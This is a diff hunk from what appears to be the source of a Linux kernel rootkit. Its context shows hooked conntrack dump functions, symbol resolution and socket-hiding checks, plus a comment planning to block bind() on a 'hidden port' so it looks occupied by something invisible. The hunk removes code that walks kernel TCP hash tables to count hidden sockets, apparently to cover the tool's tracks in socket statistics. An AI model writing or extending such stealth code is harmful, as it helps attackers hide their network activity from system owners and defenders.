@@ -925,78 +925,7 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
 /* v6.2x (critic finding): "blocks new binds on hidden port" was claimed
  * but never implemented. Do it for real: deny bind() on the hidden port
  * so the port looks permanently occupied by something invisible. */
- static struct inet_hashinfo *nch_inet_hashinfo;
-
-static struct inet_hashinfo *nch_sockstat_hashinfo;
-
-static notrace struct inet_hashinfo *nch_get_sockstat_hashinfo(void)
-{
-    if (!nch_sockstat_hashinfo) {
-        nch_sockstat_hashinfo = (struct inet_hashinfo *)
-            resolve_sym("tcp_hashinfo");
-        if (!nch_sockstat_hashinfo)
-            nch_sockstat_hashinfo = (struct inet_hashinfo *)
-                resolve_sym("inet_hashinfo");
-    }
-    return nch_sockstat_hashinfo;
-}
-
-static notrace bool nch_sockstat_sk_hidden(struct sock *sk)
-{
-    if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
-        return false;
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
-    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
-        return false;
-#endif
-    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
-        return should_hide_twsk(sk);
-    return should_hide_sock(sk);
-}
-
-notrace int nch_hidden_tcp_sock_count(void)
-{
-    struct inet_hashinfo *h = nch_get_sockstat_hashinfo();
-    int hidden = 0;
-    unsigned int i;
-
-    if (!h)
-        return 0;
-    rcu_read_lock();
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,5,0)
-    if (h->ehash) {
-        for (i = 0; i <= h->ehash_mask; i++) {
-            struct sock *sk;
-            struct hlist_nulls_node *node;
-            sk_nulls_for_each_rcu(sk, node, &h->ehash[i].chain) {
-                if (nch_sockstat_sk_hidden(sk))
-                    hidden++;
-            }
-        }
-    }
-    if (h->lhash2) {
-        for (i = 0; i <= h->lhash2_mask; i++) {
-            struct sock *sk;
-            struct hlist_nulls_node *node;
-            sk_nulls_for_each_rcu(sk, node, &h->lhash2[i].nulls_head) {
-                if (nch_sockstat_sk_hidden(sk))
-                    hidden++;
-            }
-        }
-    }
-#else
-    for (i = 0; i < INET_LHTABLE_SIZE; i++) {
-        struct sock *sk;
-        struct hlist_nulls_node *node;
-        sk_nulls_for_each_rcu(sk, node, &h->listening_hash[i].head) {
-            if (nch_sockstat_sk_hidden(sk))
-                hidden++;
-        }
-    }
-#endif
-    rcu_read_unlock();
-    return hidden;
-}
+static struct inet_hashinfo *nch_inet_hashinfo;
 
 static notrace bool nch_port_in_use(unsigned short port)
 {
